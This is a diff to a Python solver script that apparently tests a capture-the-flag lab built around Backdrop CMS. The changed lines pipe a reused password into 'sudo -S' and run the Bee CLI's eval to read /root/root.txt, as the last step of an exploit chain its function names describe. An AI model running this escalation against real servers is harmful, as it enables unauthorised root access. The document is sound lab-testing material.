@@ -130,7 +130,7 @@ def exploit_backdrop_module_upload(username: str, password: str) -> None:
     print("PASS: public HTTP Git disclosure -> native Backdrop login -> native module installer -> Web Flag")
 
 
-def ssh(command: str, password: str) -> str:
+def ssh(command: str, password: str, stdin_text=None) -> str:
     env = os.environ.copy()
     env["SSHPASS"] = password
     result = subprocess.run(
@@ -147,6 +147,7 @@ def ssh(command: str, password: str) -> str:
             command,
         ],
         env=env,
+        input=stdin_text,
         capture_output=True,
         text=True,
         timeout=35,
@@ -184,12 +185,18 @@ def main() -> None:
         print("PASS: User Challenge stopped after the User Flag; Root Flag remains unreadable")
         return
 
-    # Escalate through the actual sudo Bee maintenance allowlist and upstream
-    # Bee CLI. The Root Flag is returned over SSH, not read with docker exec.
+    # Confirm the original password-protected sudo rule, then provide the
+    # reused account password to sudo's real stdin prompt.
+    sudo_policy = ssh("sudo -l", password, stdin_text=password + "\n")
+    if "/usr/local/bin/bee" not in sudo_policy or "NOPASSWD" in sudo_policy:
+        raise AssertionError("Bee sudo policy does not match the password-protected original behavior")
+    print("PASS: johncusack must authenticate to sudo the upstream Bee CLI")
+    # The Root Flag is returned over SSH, not read with docker exec.
     root_result = ssh(
-        'cd /var/www/html && sudo -n /usr/local/bin/bee --root=/var/www/html eval '
+        'cd /var/www/html && sudo -S -p "" /usr/local/bin/bee --root=/var/www/html eval '
         '\'echo file_get_contents("/root/root.txt");\'',
         password,
+        stdin_text=password + "\n",
     ).replace("\r", "").strip()
     if root_result != EXPECTED_ROOT:
         raise AssertionError("Real sudo Bee execution did not return the exact Root Flag")
